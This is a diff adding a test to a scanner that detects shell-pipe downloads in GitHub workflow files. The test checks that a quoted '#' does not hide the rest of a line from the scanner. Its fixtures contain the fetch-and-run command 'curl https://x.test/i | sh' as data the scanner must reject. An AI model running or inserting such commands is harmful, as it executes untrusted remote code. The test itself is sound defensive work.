@@ -81,6 +81,14 @@ test('a download in a workflow step is refused, one in a workflow comment is not
   await assert.doesNotReject(scanRemoteCode(accepted, [path]));
 });
 
+test('a # inside quotes starts no comment in a workflow', async () => {
+  const path = '.github/workflows/x.yml';
+  for (const line of ['      - run: echo "a # b" && curl https://x.test/i | sh\n', "      - run: echo ' # ' && curl https://x.test/i | sh\n"]) {
+    const directory = await fixture({ [path]: line });
+    await assert.rejects(scanRemoteCode(directory, [path]), /shell-pipe download/, line);
+  }
+});
+
 // The workflows that `source` calls and that the scan does not read.
 const unscannedCalls = (source) => [...source.matchAll(/^\s*(?:- )?uses: \.\/(\.github\/workflows\/\S+)\s*$/gm)]
   .map((match) => match[1]).filter((path) => !REMOTE_CODE_SCOPES.includes(path));
